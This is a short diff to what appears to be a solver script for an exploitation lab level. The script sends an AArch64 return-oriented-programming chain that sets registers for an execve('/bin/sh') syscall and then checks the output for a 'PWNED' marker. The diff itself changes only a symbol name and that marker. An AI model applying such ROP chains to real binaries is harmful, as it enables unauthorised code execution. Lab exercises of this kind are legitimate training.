@@ -22,7 +22,7 @@ def run_level11() -> bool:
 
     chain = (b"A" * OFFSET
              + p64(gx0) + p64(elf.symbols["binsh"])      # x0 = "/bin/sh"
-             + p64(gx1) + p64(elf.symbols["argv_rop"])   # x1 = argv
+             + p64(gx1) + p64(elf.symbols["argv_lv11"])   # x1 = argv
              + p64(gx2) + p64(0)                         # x2 = NULL
              + p64(gx8) + p64(221)                       # x8 = __NR_execve
              + p64(gsvc))                                # svc #0
@@ -36,7 +36,7 @@ def run_level11() -> bool:
     io.shutdown("send")
     out = io.recvall(timeout=5).decode(errors="replace")
     print(out[-200:])
-    return "PWNED_ROP_AARCH64" in out
+    return "PWNED_ROP_AARCH64_LV11" in out
 
 
 def run() -> bool:
